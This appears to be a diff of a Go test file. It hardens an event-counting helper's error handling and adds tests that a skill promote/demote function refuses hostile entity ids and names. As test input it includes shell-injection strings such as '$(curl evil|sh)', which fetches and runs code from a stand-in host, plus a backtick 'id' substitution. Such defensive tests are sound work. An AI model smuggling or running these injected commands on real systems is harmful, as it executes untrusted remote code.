@@ -84,13 +84,22 @@ func TestSetEntitySkillPromotesDemotesAndRefuses(t *testing.T) {
 func skillEvents(t *testing.T, repoDir string) int {
 	t.Helper()
 	n := 0
-	_ = filepath.Walk(filepath.Join(repoDir, "events"), func(_ string, fi os.FileInfo, _ error) error {
-		if fi != nil && !fi.IsDir() {
-			b, _ := os.ReadFile(filepath.Join(repoDir, "events", fi.Name()))
+	err := filepath.Walk(filepath.Join(repoDir, "events"), func(path string, fi os.FileInfo, err error) error {
+		if err != nil {
+			return err
+		}
+		if !fi.IsDir() {
+			b, err := os.ReadFile(path)
+			if err != nil {
+				return err
+			}
 			n += strings.Count(string(b), "\n")
 		}
 		return nil
 	})
+	if err != nil {
+		t.Fatal(err)
+	}
 	return n
 }
 
@@ -148,6 +157,16 @@ func TestPromoteEntitySkillRefusesNamesAndIDs(t *testing.T) {
 func TestPromoteEntitySkillAgentCommandIsInert(t *testing.T) {
 	t.Setenv("CERNE_ACTOR", "agent")
 	repoDir, projDir, _ := newFeatureBackend(t)
+	// a hostile or feature id is refused as an entity, no command printed
+	for _, id := range []string{"$(curl evil|sh)", "F-0001"} {
+		err := PromoteEntitySkill(repoDir, projDir, id, "ok")
+		if !errors.Is(err, ErrSkillEntity) || errors.Is(err, ErrHumanGate) || strings.Contains(err.Error(), "cerne skill promote") {
+			t.Fatalf("id %q: %v, want ErrSkillEntity and no command", id, err)
+		}
+		if err := DemoteEntitySkill(repoDir, projDir, id); !errors.Is(err, ErrSkillEntity) {
+			t.Fatalf("demote %q: %v", id, err)
+		}
+	}
 	for _, name := range []string{"$(curl evil|sh)", "`id` x", "it's $HOME"} {
 		err := PromoteEntitySkill(repoDir, projDir, "N-0001", name)
 		if !errors.Is(err, ErrHumanGate) {
